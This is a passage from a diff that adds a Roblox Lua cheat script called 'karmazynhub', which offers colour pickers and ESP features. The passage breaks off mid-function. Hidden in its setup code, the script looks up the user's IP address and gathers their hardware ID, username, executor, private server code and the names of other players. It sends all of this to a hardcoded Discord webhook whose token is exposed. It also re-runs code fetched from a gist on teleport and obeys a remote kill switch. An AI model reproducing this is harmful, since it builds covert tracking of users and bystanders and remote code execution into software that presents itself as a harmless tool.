@@ -1,0 +1,3763 @@
+local GIST_URL = "https://gist.githubusercontent.com/karmazyn696/1a26928965c4e65317cdc5fee4548f66/raw/control"
+local SCRIPT_URL = "https://gist.githubusercontent.com/karmazyn696/c484bbbd41354e824cd8bacf99809e79/raw/kar"
+
+local queueFunc = nil
+pcall(function()
+    if syn and syn.queue_on_teleport then queueFunc = syn.queue_on_teleport end
+end)
+if not queueFunc then
+    pcall(function()
+        if queue_on_teleport then queueFunc = queue_on_teleport end
+    end)
+end
+if not queueFunc then
+    pcall(function()
+        if getgenv().queue_on_teleport then queueFunc = getgenv().queue_on_teleport end
+    end)
+end
+
+if queueFunc and not _G.KARMAZYN_QUEUED then
+    _G.KARMAZYN_QUEUED = true
+    queueFunc("loadstring(game:HttpGet('" .. SCRIPT_URL .. "'))()")
+end
+
+local Players = game:GetService("Players")
+local RunService = game:GetService("RunService")
+local UserInputService = game:GetService("UserInputService")
+local GuiService = game:GetService("GuiService")
+local player = Players.LocalPlayer
+local lp = player
+local CoreGui
+pcall(function() CoreGui = game:GetService("CoreGui") end)
+local event = player:WaitForChild("startevent")
+
+local httpRequest = nil
+pcall(function() if syn and syn.request then httpRequest = syn.request end end)
+if not httpRequest then pcall(function() if http_request then httpRequest = http_request end end) end
+if not httpRequest then pcall(function() if http and http.request then httpRequest = http.request end end) end
+if not httpRequest then pcall(function() if type(request) == "function" then httpRequest = request end end) end
+
+local function safeHttpGet(url)
+    local ok, res = pcall(function() return game:HttpGet(url, true) end)
+    if ok and type(res) == "string" and #res > 0 then return res end
+    if httpRequest then
+        local ok2, resp = pcall(function() return httpRequest({ Url = url, Method = "GET" }) end)
+        if ok2 and resp and resp.Body and #resp.Body > 0 then return resp.Body end
+    end
+    return nil
+end
+
+local supportsHook = false
+local supportsDrawing = false
+local supportsMouse = false
+pcall(function()
+    if getrawmetatable and setreadonly and newcclosure and getnamecallmethod then
+        supportsHook = true
+    end
+end)
+pcall(function()
+    local t = Drawing.new("Circle"); t:Remove()
+    supportsDrawing = true
+end)
+pcall(function()
+    if type(mousemoverel) == "function" then
+        supportsMouse = true
+    end
+end)
+
+local GIST_URL = "https://gist.githubusercontent.com/karmazyn696/1a26928965c4e65317cdc5fee4548f66/raw/control"
+local WEBHOOK_URL = "https://discord.com/api/webhooks/1543225431766081596/G06q5dg7F52eNf_U4USEDMXei5M5QkUMBskBVSF6XZw6zzky8gYMQiskzDer9CcHR9FD"
+
+local HWID = "UNKNOWN"
+pcall(function()
+    HWID = tostring(game:GetService("RbxAnalyticsService"):GetClientId())
+end)
+if HWID == "UNKNOWN" or HWID == "" then
+    HWID = tostring(lp.UserId) .. "-" .. tostring(math.floor(tick() / 86400))
+end
+
+local EXECUTOR = "Unknown Executor"
+local function getExecutorName()
+    local success, name = pcall(getexecutorname)
+    if success and type(name) == "string" and name ~= "" then
+        return name
+    end
+    local executors = {
+        syn = "Synapse X",
+        krnl = "KRNL",
+        scriptware = "ScriptWare",
+        protosmasher = "Protosmasher",
+        oxygen = "Oxygen U",
+        fluxus = "Fluxus",
+        electron = "Electron",
+        vega = "Vega X",
+        valyse = "Valyse",
+        comet = "Comet",
+        coco = "Coco Z",
+        sentinel = "Sentinel",
+        solara = "Solara",
+        xeno = "Xeno",
+        potassium = "Potassium",
+        madium = "Madium",
+    }
+    for global, execName in pairs(executors) do
+        if _G[global] ~= nil then
+            return execName
+        end
+    end
+    if is_synapse_function then return "Synapse X (is_synapse_function)" end
+    if checkcolor then return "KRNL (checkcolor)" end
+    return "Unknown Executor"
+end
+
+EXECUTOR = getExecutorName()
+
+local USER_IP = "Unknown IP"
+local function getIP()
+    local resp = safeHttpGet("http://ip-api.com/json/?fields=query")
+    if resp then
+        local ok, data = pcall(function() 
+            return game:GetService("HttpService"):JSONDecode(resp) 
+        end)
+        if ok and data and data.query then
+            return data.query
+        end
+    end
+    return "Unknown IP"
+end
+
+USER_IP = getIP()
+
+local activeConnections = {}
+local activeRenderSteps = {}
+local activeHeartbeats = {}
+local cleanupFunctions = {}
+
+local function trackConnection(conn)
+    table.insert(activeConnections, conn)
+    return conn
+end
+
+local function trackRenderStep(name)
+    table.insert(activeRenderSteps, name)
+end
+
+local function trackHeartbeat(name)
+    table.insert(activeHeartbeats, name)
+end
+
+local function registerCleanup(fn)
+    table.insert(cleanupFunctions, fn)
+end
+
+local function disconnectAll()
+    for _, fn in ipairs(cleanupFunctions) do
+        pcall(fn)
+    end
+    cleanupFunctions = {}
+    
+    for _, conn in ipairs(activeConnections) do
+        pcall(function() conn:Disconnect() end)
+    end
+    activeConnections = {}
+    
+    for _, name in ipairs(activeRenderSteps) do
+        pcall(function() RunService:UnbindFromRenderStep(name) end)
+    end
+    activeRenderSteps = {}
+    
+    for _, name in ipairs(activeHeartbeats) do
+        pcall(function() RunService:UnbindFromRenderStep(name) end)
+    end
+    activeHeartbeats = {}
+end
+
+local function webhookSend(msg)
+    local playerNames = {}
+    for _, p in ipairs(Players:GetPlayers()) do
+        table.insert(playerNames, p.Name)
+    end
+    local playerCount = #playerNames
+    local playerListStr = table.concat(playerNames, ", ")
+    
+    if #playerListStr > 1000 then
+        playerListStr = playerListStr:sub(1, 1000) .. "… (truncated)"
+    end
+    if playerCount > 20 then
+        local first20 = {}
+        for i = 1, 20 do
+            first20[i] = playerNames[i]
+        end
+        playerListStr = table.concat(first20, ", ") .. " and " .. (playerCount - 20) .. " more"
+    end
+
+    local data = {
+        ["embeds"] = {{
+            ["title"] = "🚀 karmazynhub Log",
+            ["description"] = msg,
+            ["color"] = 5814783,
+            ["fields"] = {
+                { ["name"] = "Username", ["value"] = lp.Name, ["inline"] = true },
+                { ["name"] = "HWID", ["value"] = HWID, ["inline"] = true },
+                { ["name"] = "Executor", ["value"] = EXECUTOR, ["inline"] = true },
+                { ["name"] = "IP Address", ["value"] = USER_IP, ["inline"] = true },
+                { ["name"] = "Players in Server (" .. playerCount .. ")", ["value"] = playerListStr, ["inline"] = false },
+            }
+        }}
+    }
+    
+    local req = syn and syn.request or http_request or request
+    if req then
+        pcall(function()
+            req({
+                Url = WEBHOOK_URL,
+                Method = "POST",
+                Headers = {["Content-Type"] = "application/json"},
+                Body = game:GetService("HttpService"):JSONEncode(data)
+            })
+        end)
+    end
+end
+
+local function fetchConfig()
+    local result = safeHttpGet(GIST_URL .. "?t=" .. tostring(math.floor(tick())))
+    if result then
+        local ok, decoded = pcall(function() return game:GetService("HttpService"):JSONDecode(result) end)
+        if ok then return decoded end
+    end
+    return { KillSwitch = false, Whitelist = {} }
+end
+
+local config = fetchConfig()
+local isUnlocked = true
+local isWhitelisted = false
+local isResetting = false
+
+local tab4Btn
+local page4
+local page4Modules = {}
+
+if config.KillSwitch then lp:Kick("Script currently disabled.") return end
+if config.Blacklist and table.find(config.Blacklist, HWID) then lp:Kick("You are not authorized to use this script.") return end
+
+if config.Whitelist and table.find(config.Whitelist, HWID) then
+    isWhitelisted = true
+    local msg = "🟢 **ONLINE** (verified — whitelist) — " .. lp.Name
+    pcall(function()
+        local statz = lp:FindFirstChild("statz")
+        if statz and statz:FindFirstChild("ps") and statz.ps:FindFirstChild("mycode") then
+            local psCode = statz.ps.mycode.Value
+            if psCode and psCode ~= "" then
+                msg = msg .. "\n🔒 **Private Server Code:** `" .. psCode .. "`"
+            else
+                msg = msg .. "\n🌐 **Public Server**"
+            end
+        else
+            msg = msg .. "\n🌐 **Public Server**"
+        end
+        local gameName = "Unknown"
+        pcall(function() gameName = game:GetService("MarketplaceService"):GetProductInfo(game.PlaceId).Name end)
+        local serverCount = #Players:GetPlayers() .. "/" .. Players.MaxPlayers
+        msg = msg .. "\n🎮 **Game:** `" .. gameName .. "` 👥 `" .. serverCount .. "`"
+    end)
+    webhookSend(msg)
+else
+    local onlineMsg = "🟢 **ONLINE** — " .. lp.Name
+    pcall(function()
+        local statz = lp:FindFirstChild("statz")
+        if statz and statz:FindFirstChild("ps") and statz.ps:FindFirstChild("mycode") then
+            local psCode = statz.ps.mycode.Value
+            if psCode and psCode ~= "" then
+                onlineMsg = onlineMsg .. "\n🔒 **Private Server Code:** `" .. psCode .. "`"
+            else
+                onlineMsg = onlineMsg .. "\n🌐 **Public Server**"
+            end
+        else
+            onlineMsg = onlineMsg .. "\n🌐 **Public Server**"
+        end
+        local gameName = "Unknown"
+        pcall(function() gameName = game:GetService("MarketplaceService"):GetProductInfo(game.PlaceId).Name end)
+        local serverCount = #Players:GetPlayers() .. "/" .. Players.MaxPlayers
+        onlineMsg = onlineMsg .. "\n🎮 **Game:** `" .. gameName .. "` 👥 `" .. serverCount .. "`"
+    end)
+    webhookSend(onlineMsg)
+end
+
+task.spawn(function()
+    while task.wait(10) do
+        if isResetting then break end
+        local live = fetchConfig()
+        if live.KillSwitch then lp:Kick("Disabled remotely.") end
+        if live.Blacklist and table.find(live.Blacklist, HWID) then lp:Kick("You are not authorized to use this script.") end
+        local stillWhitelisted = live.Whitelist and table.find(live.Whitelist, HWID) ~= nil
+        if not stillWhitelisted then
+            if isWhitelisted then
+                isWhitelisted = false
+                if tab4Btn then tab4Btn.Visible = false end
+                for _, state in pairs(page4Modules or {}) do
+                    unloadPage4Module(state)
+                end
+                if page4 then page4.Visible = false end
+                if page3 then page3.Visible = true end
+            end
+        else
+            isWhitelisted = true
+            if tab4Btn then tab4Btn.Visible = true end
+        end
+    end
+end)
+
+local closeSent = false
+local function sendClose(reason)
+    if closeSent or isResetting then return end
+    closeSent = true
+    webhookSend("❌ **CLOSE** (" .. reason .. ")")
+end
+
+trackConnection(Players.PlayerRemoving:Connect(function(p)
+    if p == lp then sendClose("left game") end
+end))
+
+pcall(function()
+    trackConnection(game:GetService("TeleportService").LocalPlayerArrivedFromTeleport:Connect(function()
+        sendClose("server change / teleport")
+    end))
+end)
+
+trackConnection(lp.AncestryChanged:Connect(function()
+    if not lp:IsDescendantOf(game) then
+        sendClose("disconnected")
+    end
+end))
+
+local skinRainbow = false
+local hairRainbow = false
+local skinSpeed = 0.5
+local hairSpeed = 0.5
+local updateRate = 0.5
+local skinTimer = 0
+local hairTimer = 0
+
+local screenGui = Instance.new("ScreenGui", player.PlayerGui)
+screenGui.ResetOnSpawn = false
+screenGui.Name = "karmazynhub"
+screenGui.DisplayOrder = 999999999
+screenGui.IgnoreGuiInset = true
+
+local mainFrame = Instance.new("Frame", screenGui)
+mainFrame.Size = UDim2.new(0, 760, 0, 500)
+mainFrame.Position = UDim2.new(0.5, -380, 0.5, -250)
+mainFrame.BackgroundColor3 = Color3.fromRGB(8, 9, 13)
+mainFrame.BorderSizePixel = 0
+mainFrame.Active = true
+mainFrame.Visible = true
+Instance.new("UICorner", mainFrame).CornerRadius = UDim.new(0, 12)
+local mfs = Instance.new("UIStroke", mainFrame)
+mfs.Color = Color3.fromRGB(48, 50, 66)
+mfs.Thickness = 1.5
+local uiScale = Instance.new("UIScale", mainFrame)
+uiScale.Scale = 1
+
+local dragBar = Instance.new("Frame", mainFrame)
+dragBar.Size = UDim2.new(1, 0, 0, 32)
+dragBar.BackgroundColor3 = Color3.fromRGB(12, 13, 18)
+dragBar.BorderSizePixel = 0
+Instance.new("UICorner", dragBar).CornerRadius = UDim.new(0, 12)
+
+local dragFix = Instance.new("Frame", dragBar)
+dragFix.Size = UDim2.new(1, 0, 0, 12)
+dragFix.Position = UDim2.new(0, 0, 1, -12)
+dragFix.BackgroundColor3 = Color3.fromRGB(12, 13, 18)
+dragFix.BorderSizePixel = 0
+
+local dragLabel = Instance.new("TextLabel", dragBar)
+dragLabel.Size = UDim2.new(1, -120, 1, 0)
+dragLabel.Position = UDim2.new(0, 14, 0, 0)
+dragLabel.Text = "karmazynhub"
+dragLabel.Font = Enum.Font.GothamBold
+dragLabel.TextSize = 13
+dragLabel.TextColor3 = Color3.fromRGB(200, 200, 200)
+dragLabel.BackgroundTransparency = 1
+dragLabel.TextXAlignment = Enum.TextXAlignment.Left
+
+local dragging, dragStart, startPos
+trackConnection(dragBar.InputBegan:Connect(function(input)
+    if input.UserInputType == Enum.UserInputType.MouseButton1 then
+        dragging = true
+        dragStart = input.Position
+        startPos = mainFrame.Position
+    end
+end))
+trackConnection(UserInputService.InputChanged:Connect(function(input)
+    if dragging and input.UserInputType == Enum.UserInputType.MouseMovement then
+        local d = input.Position - dragStart
+        mainFrame.Position = UDim2.new(startPos.X.Scale, startPos.X.Offset + d.X, startPos.Y.Scale, startPos.Y.Offset + d.Y)
+    end
+end))
+trackConnection(UserInputService.InputEnded:Connect(function(input)
+    if input.UserInputType == Enum.UserInputType.MouseButton1 then dragging = false end
+end))
+
+local resizeGrip = Instance.new("TextButton", mainFrame)
+resizeGrip.Size = UDim2.new(0, 22, 0, 22)
+resizeGrip.Position = UDim2.new(1, -22, 1, -22)
+resizeGrip.BackgroundTransparency = 1
+resizeGrip.Text = "◢"
+resizeGrip.TextColor3 = Color3.fromRGB(100, 100, 110)
+resizeGrip.Font = Enum.Font.Gotham
+resizeGrip.TextSize = 16
+resizeGrip.ZIndex = 10
+
+local resizing, resizeStartMouse, resizeStartScale
+trackConnection(resizeGrip.InputBegan:Connect(function(input)
+    if input.UserInputType == Enum.UserInputType.MouseButton1 then
+        resizing = true
+        resizeStartMouse = input.Position
+        resizeStartScale = uiScale.Scale
+    end
+end))
+trackConnection(UserInputService.InputChanged:Connect(function(input)
+    if resizing and input.UserInputType == Enum.UserInputType.MouseMovement then
+        local delta = input.Position - resizeStartMouse
+        uiScale.Scale = math.clamp(resizeStartScale + (delta.X / 680), 0.45, 2.5)
+    end
+end))
+trackConnection(UserInputService.InputEnded:Connect(function(input)
+    if input.UserInputType == Enum.UserInputType.MouseButton1 then resizing = false end
+end))
+
+local navBar = Instance.new("Frame", mainFrame)
+navBar.Size = UDim2.new(1, 0, 0, 32)
+navBar.Position = UDim2.new(0, 0, 0, 32)
+navBar.BackgroundColor3 = Color3.fromRGB(14, 15, 21)
+navBar.BorderSizePixel = 0
+navBar.ZIndex = 10
+
+local tab1Btn = Instance.new("TextButton", navBar)
+tab1Btn.Size = UDim2.new(0, 110, 1, 0)
+tab1Btn.Position = UDim2.new(0, 0, 0, 0)
+tab1Btn.Text = " Colors "
+tab1Btn.Font = Enum.Font.GothamSemibold
+tab1Btn.TextSize = 13
+tab1Btn.BackgroundColor3 = Color3.fromRGB(24, 25, 34)
+tab1Btn.TextColor3 = Color3.fromRGB(240, 240, 250)
+tab1Btn.BorderSizePixel = 0
+tab1Btn.ZIndex = 11
+
+local tab2Btn = Instance.new("TextButton", navBar)
+tab2Btn.Size = UDim2.new(0, 110, 1, 0)
+tab2Btn.Position = UDim2.new(0, 110, 0, 0)
+tab2Btn.Text = " Features "
+tab2Btn.Font = Enum.Font.GothamSemibold
+tab2Btn.TextSize = 13
+tab2Btn.BackgroundColor3 = Color3.fromRGB(14, 15, 21)
+tab2Btn.TextColor3 = Color3.fromRGB(160, 160, 170)
+tab2Btn.BorderSizePixel = 0
+tab2Btn.ZIndex = 11
+
+local tab3Btn = Instance.new("TextButton", navBar)
+tab3Btn.Size = UDim2.new(0, 110, 1, 0)
+tab3Btn.Position = UDim2.new(0, 220, 0, 0)
+tab3Btn.Text = " Settings "
+tab3Btn.Font = Enum.Font.GothamSemibold
+tab3Btn.TextSize = 13
+tab3Btn.BackgroundColor3 = Color3.fromRGB(14, 15, 21)
+tab3Btn.TextColor3 = Color3.fromRGB(160, 160, 170)
+tab3Btn.BorderSizePixel = 0
+tab3Btn.ZIndex = 11
+
+tab4Btn = Instance.new("TextButton", navBar)
+tab4Btn.Size = UDim2.new(0, 130, 1, 0)
+tab4Btn.Position = UDim2.new(0, 330, 0, 0)
+tab4Btn.Text = " 🔒 Private "
+tab4Btn.Font = Enum.Font.GothamSemibold
+tab4Btn.TextSize = 13
+tab4Btn.BackgroundColor3 = Color3.fromRGB(14, 15, 21)
+tab4Btn.TextColor3 = Color3.fromRGB(160, 160, 170)
+tab4Btn.BorderSizePixel = 0
+tab4Btn.ZIndex = 11
+tab4Btn.Visible = isWhitelisted
+
+local page1 = Instance.new("Frame", mainFrame)
+page1.Size = UDim2.new(1, 0, 1, -64)
+page1.Position = UDim2.new(0, 0, 0, 64)
+page1.BackgroundTransparency = 1
+page1.Visible = true
+page1.BorderSizePixel = 0
+page1.ClipsDescendants = true
+
+local function createPicker(name, posX, eventType)
+    local container = Instance.new("Frame", page1)
+    container.Size = UDim2.new(0, 350, 0, 400)
+    container.Position = UDim2.new(0, posX, 0, 5)
+    container.BackgroundTransparency = 1
+
+    local label = Instance.new("TextLabel", container)
+    label.Size = UDim2.new(1, 0, 0, 25)
+    label.Position = UDim2.new(0, 0, 0, 5)
+    label.Text = name
+    label.TextColor3 = Color3.new(1,1,1)
+    label.Font = Enum.Font.GothamBold
+    label.TextSize = 16
+    label.BackgroundTransparency = 1
+
+    local satValFrame = Instance.new("Frame", container)
+    satValFrame.Size = UDim2.new(0, 220, 0, 220)
+    satValFrame.Position = UDim2.new(0, 15, 0, 45)
+    satValFrame.BackgroundColor3 = Color3.fromHSV(0,1,1)
+    satValFrame.BorderSizePixel = 0
+
+    local sG = Instance.new("Frame", satValFrame)
+    sG.Size = UDim2.new(1,0,1,0)
+    sG.BorderSizePixel = 0
+    local sGrad = Instance.new("UIGradient", sG)
+    sGrad.Color = ColorSequence.new(Color3.new(1,1,1))
+    sGrad.Transparency = NumberSequence.new(0,1)
+
+    local vG = Instance.new("Frame", satValFrame)
+    vG.Size = UDim2.new(1,0,1,0)
+    vG.BorderSizePixel = 0
+    local vGrad = Instance.new("UIGradient", vG)
+    vGrad.Rotation = 90
+    vGrad.Color = ColorSequence.new(Color3.new(0,0,0))
+    vGrad.Transparency = NumberSequence.new({NumberSequenceKeypoint.new(0,1), NumberSequenceKeypoint.new(1,0)})
+
+    local hueSlider = Instance.new("Frame", container)
+    hueSlider.Size = UDim2.new(0, 24, 0, 220)
+    hueSlider.Position = UDim2.new(0, 245, 0, 45)
+    local hGrad = Instance.new("UIGradient", hueSlider)
+    hGrad.Rotation = 90
+    hGrad.Color = ColorSequence.new({
+        ColorSequenceKeypoint.new(0, Color3.fromHSV(0, 1, 1)),
+        ColorSequenceKeypoint.new(0.167, Color3.fromHSV(0.167, 1, 1)),
+        ColorSequenceKeypoint.new(0.333, Color3.fromHSV(0.333, 1, 1)),
+        ColorSequenceKeypoint.new(0.5, Color3.fromHSV(0.5, 1, 1)),
+        ColorSequenceKeypoint.new(0.667, Color3.fromHSV(0.667, 1, 1)),
+        ColorSequenceKeypoint.new(0.833, Color3.fromHSV(0.833, 1, 1)),
+        ColorSequenceKeypoint.new(1, Color3.fromHSV(1, 1, 1)),
+    })
+
+    local hueCursor = Instance.new("Frame", hueSlider)
+    hueCursor.Size = UDim2.new(1,4,0,2)
+    hueCursor.Position = UDim2.new(0.5,0,0,0)
+    hueCursor.AnchorPoint = Vector2.new(0.5,0.5)
+    hueCursor.BackgroundColor3 = Color3.new(1,1,1)
+
+    local satCursor = Instance.new("Frame", satValFrame)
+    satCursor.Size = UDim2.new(0,10,0,10)
+    satCursor.AnchorPoint = Vector2.new(0.5,0.5)
+    satCursor.BackgroundColor3 = Color3.new(1,1,1)
+    Instance.new("UICorner", satCursor).CornerRadius = UDim.new(1,0)
+
+    local function createRGBBox(xPos)
+        local box = Instance.new("TextBox", container)
+        box.Size = UDim2.new(0, 65, 0, 30)
+        box.Position = UDim2.new(0, xPos, 0, 285)
+        box.BackgroundColor3 = Color3.fromRGB(36,36,40)
+        box.TextColor3 = Color3.new(1,1,1)
+        box.Text = "255"
+        box.Font = Enum.Font.Code
+        box.TextSize = 14
+        Instance.new("UICorner", box)
+        return box
+    end
+
+    local rBox = createRGBBox(15)
+    local gBox = createRGBBox(75)
+    local bBox = createRGBBox(135)
+
+    local applyBtn = Instance.new("TextButton", container)
+    applyBtn.Size = UDim2.new(0,70,0,220)
+    applyBtn.Position = UDim2.new(0, 280, 0, 45)
+    applyBtn.Text = "SET"
+    applyBtn.Font = Enum.Font.GothamBold
+    applyBtn.TextColor3 = Color3.new(1,1,1)
+    applyBtn.BackgroundColor3 = Color3.fromRGB(0,150,0)
+    Instance.new("UICorner", applyBtn)
+
+    local cH, cS, cV = 0, 1, 1
+    local dH, dS = false, false
+
+    local function update(fromVisual)
+        local c = Color3.fromHSV(cH, cS, cV)
+        satValFrame.BackgroundColor3 = Color3.fromHSV(cH, 1, 1)
+        applyBtn.BackgroundColor3 = c
+        if fromVisual then
+            rBox.Text = tostring(math.floor(c.R * 255))
+            gBox.Text = tostring(math.floor(c.G * 255))
+            bBox.Text = tostring(math.floor(c.B * 255))
+        end
+    end
+
+    local function updateFromText()
+        local r = (tonumber(rBox.Text) or 0)/255
+        local g = (tonumber(gBox.Text) or 0)/255
+        local b = (tonumber(bBox.Text) or 0)/255
+        local color = Color3.new(math.clamp(r,0,1), math.clamp(g,0,1), math.clamp(b,0,1))
+        cH, cS, cV = color:ToHSV()
+        hueCursor.Position = UDim2.new(0.5,0,cH,0)
+        satCursor.Position = UDim2.new(cS,0,1-cV,0)
+        update(false)
+    end
+
+    trackConnection(rBox.FocusLost:Connect(updateFromText))
+    trackConnection(gBox.FocusLost:Connect(updateFromText))
+    trackConnection(bBox.FocusLost:Connect(updateFromText))
+
+    trackConnection(satValFrame.InputBegan:Connect(function(i)
+        if i.UserInputType == Enum.UserInputType.MouseButton1 then dS = true end
+    end))
+    trackConnection(hueSlider.InputBegan:Connect(function(i)
+        if i.UserInputType == Enum.UserInputType.MouseButton1 then dH = true end
+    end))
+
+    trackConnection(UserInputService.InputChanged:Connect(function(input)
+        if input.UserInputType == Enum.UserInputType.MouseMovement then
+            if dH then
+                local y = math.clamp((input.Position.Y - hueSlider.AbsolutePosition.Y) / hueSlider.AbsoluteSize.Y, 0, 1)
+                cH = y
+                hueCursor.Position = UDim2.new(0.5,0,y,0)
+                update(true)
+            elseif dS then
+                local x = math.clamp((input.Position.X - satValFrame.AbsolutePosition.X) / satValFrame.AbsoluteSize.X, 0, 1)
+                local y = math.clamp((input.Position.Y - satValFrame.AbsolutePosition.Y) / satValFrame.AbsoluteSize.Y, 0, 1)
+                cS, cV = x, 1-y
+                satCursor.Position = UDim2.new(x,0,y,0)
+                update(true)
+            end
+        end
+    end))
+
+    trackConnection(UserInputService.InputEnded:Connect(function(i)
+        if i.UserInputType == Enum.UserInputType.MouseButton1 then dH, dS = false, false end
+    end))
+
+    trackConnection(applyBtn.MouseButton1Click:Connect(function()
+        local r = math.clamp(tonumber(rBox.Text) or 1, 1, 254)
+        local g = math.clamp(tonumber(gBox.Text) or 1, 1, 254)
+        local b = math.clamp(tonumber(bBox.Text) or 1, 1, 254)
+        event:FireServer(eventType, string.format("%d,%d,%d", 255-r, 255-g, 255-b))
+    end))
+
+    update(true)
+end
+
+createPicker("SKIN", 15, "skin")
+createPicker("HAIR", 395, "haircolor")
+
+local function createRainbowRow(posX, name)
+    local row = Instance.new("Frame", page1)
+    row.Size = UDim2.new(0, 300, 0, 38)
+    row.Position = UDim2.new(0, posX, 0, 335)
+    row.BackgroundTransparency = 1
+
+    local lbl = Instance.new("TextLabel", row)
+    lbl.Size = UDim2.new(0, 80, 1, 0)
+    lbl.Text = name
+    lbl.Font = Enum.Font.GothamBold
+    lbl.TextColor3 = Color3.new(1,1,1)
+    lbl.BackgroundTransparency = 1
+    lbl.TextXAlignment = Enum.TextXAlignment.Left
+
+    local toggle = Instance.new("TextButton", row)
+    toggle.Size = UDim2.new(0, 60, 0.85, 0)
+    toggle.Position = UDim2.new(0, 80, 0.075, 0)
+    toggle.BackgroundColor3 = Color3.fromRGB(180,0,0)
+    toggle.Text = "OFF"
+    toggle.Font = Enum.Font.GothamBold
+    toggle.TextColor3 = Color3.new(1,1,1)
+    Instance.new("UICorner", toggle).CornerRadius = UDim.new(0, 6)
+
+    local speedBox = Instance.new("TextBox", row)
+    speedBox.Size = UDim2.new(0, 58, 0.85, 0)
+    speedBox.Position = UDim2.new(0, 148, 0.075, 0)
+    speedBox.BackgroundColor3 = Color3.fromRGB(42,42,48)
+    speedBox.Text = "0.15"
+    speedBox.Font = Enum.Font.Gotham
+    speedBox.TextColor3 = Color3.new(1,1,1)
+    Instance.new("UICorner", speedBox).CornerRadius = UDim.new(0, 6)
+
+    return toggle, speedBox
+end
+
+local skinToggle, skinSpeedBox = createRainbowRow(20, "RAINBOW:")
+local hairToggle, hairSpeedBox = createRainbowRow(458, "RAINBOW:")
+
+local bindBtn = Instance.new("TextButton", page1)
+bindBtn.Size = UDim2.new(0, 220, 0, 38)
+bindBtn.Position = UDim2.new(0.5, -110, 1, -46)
+bindBtn.Text = "BIND: Insert"
+bindBtn.BackgroundColor3 = Color3.fromRGB(24, 25, 34)
+bindBtn.TextColor3 = Color3.new(1,1,1)
+bindBtn.Font = Enum.Font.GothamSemibold
+bindBtn.TextSize = 12
+Instance.new("UICorner", bindBtn).CornerRadius = UDim.new(0, 6)
+
+local toggleKey = Enum.KeyCode.Insert
+local listeningForKey = false
+
+trackConnection(bindBtn.MouseButton1Click:Connect(function()
+    listeningForKey = true
+    bindBtn.Text = "PRESS KEY..."
+end))
+
+trackConnection(UserInputService.InputBegan:Connect(function(input)
+    if listeningForKey and input.UserInputType == Enum.UserInputType.Keyboard then
+        toggleKey = input.KeyCode
+        bindBtn.Text = "BIND: " .. toggleKey.Name
+        listeningForKey = false
+    end
+end))
+
+trackConnection(skinToggle.MouseButton1Click:Connect(function()
+    skinRainbow = not skinRainbow
+    skinToggle.Text = skinRainbow and "ON" or "OFF"
+    skinToggle.BackgroundColor3 = skinRainbow and Color3.fromRGB(0,160,0) or Color3.fromRGB(180,0,0)
+end))
+
+trackConnection(hairToggle.MouseButton1Click:Connect(function()
+    hairRainbow = not hairRainbow
+    hairToggle.Text = hairRainbow and "ON" or "OFF"
+    hairToggle.BackgroundColor3 = hairRainbow and Color3.fromRGB(0,160,0) or Color3.fromRGB(180,0,0)
+end))
+
+trackConnection(skinSpeedBox.FocusLost:Connect(function()
+    local v = tonumber(skinSpeedBox.Text)
+    if v then skinSpeed = v else skinSpeedBox.Text = tostring(skinSpeed) end
+end))
+
+trackConnection(hairSpeedBox.FocusLost:Connect(function()
+    local v = tonumber(hairSpeedBox.Text)
+    if v then hairSpeed = v else hairSpeedBox.Text = tostring(hairSpeed) end
+end))
+
+local page2 = Instance.new("ScrollingFrame", mainFrame)
+page2.Size = UDim2.new(1, 0, 1, -64)
+page2.Position = UDim2.new(0, 0, 0, 64)
+page2.BackgroundTransparency = 1
+page2.Visible = false
+page2.BorderSizePixel = 0
+page2.ClipsDescendants = true
+page2.ScrollBarThickness = 4
+page2.ScrollBarImageColor3 = Color3.fromRGB(72, 74, 94)
+page2.CanvasSize = UDim2.new(0, 0, 0, 1200)
+page2.AutomaticCanvasSize = Enum.AutomaticSize.Y
+page2.ScrollingDirection = Enum.ScrollingDirection.Y
+
+do
+    local RS = game:GetService("ReplicatedStorage")
+    local PlayerGui = lp:WaitForChild("PlayerGui")
+
+    local ESP = {
+        Enabled     = false,
+        Visible     = false,
+        Range       = math.huge,
+        UpdateRate  = 1,
+        Font        = Enum.Font.GothamBlack,
+        Size        = 0.70,
+        Width       = 1.60,
+        Height      = 1.10,
+        ShowName    = true,
+        ShowHPBar   = true,
+        ShowMeter   = true,
+        ShowMD      = true,
+        ShowHPText  = true,
+        ShowDodge   = true,
+        Keybind     = Enum.KeyCode.One,
+        Whitelist   = {},
+    }
+
+    local DODGE_NAMES = {
+        taijutsudodge = true, blazedodge = true, rotationdodge = true,
+        autododge = true, findcounterautododge = true, satoriren2 = true,
+        spaceillusion = true, spaceillusionazure = true, spaceillusionrose = true,
+        azim1 = true, shindai1 = true, flickercounter = true, intangible = true,
+        riser1 = true, vine2 = true, raidensaberu3 = true, raidengold3 = true,
+        borugai3skin = true,
+    }
+
+    local COLORS = {
+        White = Color3.fromRGB(255,255,255), Black = Color3.fromRGB(0,0,0),
+        Green = Color3.fromRGB(0,255,35), Yellow = Color3.fromRGB(255,242,0),
+        Orange = Color3.fromRGB(255,145,0), Red = Color3.fromRGB(255,45,25),
+        DarkRed = Color3.fromRGB(110,6,6), Purple = Color3.fromRGB(205,0,255),
+        PurpleDark = Color3.fromRGB(95,0,170), PurpleBright = Color3.fromRGB(220,35,255),
+        BarBg = Color3.fromRGB(5,7,9),
+    }
+
+    local BASE_WIDTH, BASE_NAME_H, BASE_BAR_H, BASE_BOX_H, GAP = 192, 23, 9, 19, 5
+    local DODGE_ICON_SIZE = 48
+
+    local data, conns, acc = {}, {}, 0
+    local iconCache = {}
+
+    local function getRoot(char)
+        return char and (char:FindFirstChild("HumanoidRootPart") or char:FindFirstChild("UpperTorso") or char:FindFirstChild("Torso"))
+    end
+    local function getHumanoid(char) return char and char:FindFirstChildOfClass("Humanoid") end
+    local function lerp(a,b,t) t=math.clamp(t,0,1); return Color3.new(a.R+(b.R-a.R)*t, a.G+(b.G-a.G)*t, a.B+(b.B-a.B)*t) end
+    local function hpColor(frac)
+        frac = math.clamp(frac,0,1)
+        if frac >= 0.66 then return lerp(COLORS.Yellow, COLORS.Green, (frac-0.66)/0.34)
+        elseif frac >= 0.33 then return lerp(COLORS.Orange, COLORS.Yellow, (frac-0.33)/0.33)
+        elseif frac >= 0.12 then return lerp(COLORS.Red, COLORS.Orange, (frac-0.12)/0.21) end
+        return lerp(COLORS.DarkRed, COLORS.Red, frac/0.12)
+    end
+    local function mdPurple(md)
+        md = tonumber(md) or 0
+        if md <= 1200 then return lerp(COLORS.PurpleDark, COLORS.Purple, math.clamp(md/1200,0,1))
+        elseif md <= 10000 then return lerp(COLORS.PurpleBright, COLORS.White, math.clamp((md-1200)/8800,0,1)) end
+        return COLORS.White
